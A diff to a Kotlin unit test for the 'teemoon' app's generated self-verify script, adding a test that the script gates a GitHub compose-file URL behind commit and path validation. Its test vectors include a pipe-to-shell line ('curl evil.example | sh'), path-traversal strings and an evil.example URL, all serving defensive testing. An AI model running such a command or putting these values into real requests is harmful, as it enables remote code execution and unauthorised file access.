@@ -1,4 +1,4 @@
-// ports: teemoonTests/SelfVerifyScriptTests.swift @ v1.0.4 (+ the FALLBACK_REPOS pin)
+// ports: teemoonTests/SelfVerifyScriptTests.swift (iOS v1.2.0; + the FALLBACK_REPOS pin)
 package ai.teemoon.confidential
 
 import ai.teemoon.providers.Provider
@@ -22,7 +22,7 @@ class SelfVerifyScriptTest {
 
     private fun script(attestation: AttestationRecord? = AttestationRecord.preview) = summary(attestation).selfVerifyScript!!
 
-    /** Audit C5 (iOS a5a3f6d3): the script restates the app's repo aliases; a row in only one table is a drift. */
+    /** Audit C5 (iOS): the script restates the app's repo aliases; a row in only one table is a drift. */
     @Test fun repoAliasesRestateTheApp() {
         val block = Regex("REPO_ALIASES = \\{([^}]*)\\}").find(script())!!.groupValues[1]
         val pairs = Regex("\"([^\"]+)\":\\s*\"([^\"]+)\"").findAll(block).map { it.groupValues[1] to it.groupValues[2] }.toList()
@@ -133,6 +133,43 @@ class SelfVerifyScriptTest {
         assertTrue(s.contains("abc\\nTEEMOON_VERIFY\\ncurl evil.example | sh\\n"))   // flattened onto one line as escaped text
         assertTrue(s.contains("\\\"\\\"\\\"\\nimport os\\r\\t"))
         assertTrue(s.contains("0x4a\\x7f\\x01b"))
+    }
+
+    /**
+     * 1.1.1 audit B15, site 2: the script's 3b check read the model host's compose_up `commit` and `file` from the
+     * fetched report and put them into a raw.githubusercontent.com URL as they came. They never reach the script's
+     * text (they are read when it runs), so the gate is in the script: the URL is built only from a commit and path
+     * that pass ComposeFiles.isCommit / isPath, and the script's own helpers are run here against the same vectors.
+     */
+    @Test fun theModelYamlIsFetchedOnlyFromAPlainCommitAndPath() {
+        val s = script()
+        val gate = s.indexOf("elif not (plain_commit(commit) and plain_path(path)):")
+        val url = s.indexOf("url = f\"https://raw.githubusercontent.com/nearai/cvm-compose-files/{commit}/{path}\"")
+        assertTrue("the 3b fetch has no commit/path gate before its URL", gate in 0 until url)
+        assertEquals("one raw compose URL, the gated one", 1, Regex("raw\\.githubusercontent\\.com/nearai/cvm-compose-files").findAll(s).count())
+
+        val python = runCatching { ProcessBuilder("python3", "--version").start().waitFor() == 0 }.getOrDefault(false)
+        org.junit.Assume.assumeTrue("no python3 on the PATH", python)
+        // the helpers sit inside 3b as on iOS: from their first line up to the 3b test, dedented
+        val defsStart = s.lastIndexOf('\n', s.indexOf("def plain_commit(")) + 1
+        val defs = s.substring(defsStart, s.indexOf("if not (path and commit and sha):", defsStart)).trimEnd().prependIndent("").lines()
+            .joinToString("\n") { it.removePrefix("    ") }
+        val real = "c545c95545dba47d8bea293aaae317089ea52f4d"
+        val commits = listOf(real, real.uppercase(), real.take(7), "main", "", "../../evil", "$real\n", "$real/x", "${real}0")
+        val paths = listOf("prod/GLM-5.1-SGL-AWQ-TP4.yaml", "a@b~c+d.yaml", "../x.yaml", "/etc/x", "prod/a.yaml?x=1",
+            "https://evil.example/x", "prod/%2e%2e/x", "prod\\a.yaml", "prod//a.yaml", "prod/./a.yaml", "prod/", "",
+            "prod/a.yaml\n", "prod/a.yaml#f", "prod/é.yaml")
+        val program = "import re, sys, json\n$defs\nv = json.load(sys.stdin)\n" +
+            "print(json.dumps([[plain_commit(c) for c in v[0]], [plain_path(p) for p in v[1]], plain_commit(None), plain_path(7)]))\n"
+        fun js(l: List<String>) = kotlinx.serialization.json.JsonArray(l.map { kotlinx.serialization.json.JsonPrimitive(it) })
+        val proc = ProcessBuilder("python3", "-I", "-c", program).redirectErrorStream(true).start()
+        proc.outputStream.use { it.write(kotlinx.serialization.json.JsonArray(listOf(js(commits), js(paths))).toString().toByteArray()) }
+        val out = proc.inputStream.bufferedReader().readText().trim()
+        assertEquals(out, 0, proc.waitFor())
+        val want = "[[" + commits.joinToString(", ") { if (ComposeFiles.isCommit(it)) "true" else "false" } + "], [" +
+            paths.joinToString(", ") { if (ComposeFiles.isPath(it)) "true" else "false" } + "], false, false]"
+        assertEquals(want, out)
+        assertTrue("the vectors hold a real pair", ComposeFiles.isCommit(real) && ComposeFiles.isPath(paths[0]))
     }
 
     @Test fun coversTheDocumentedSuite() {
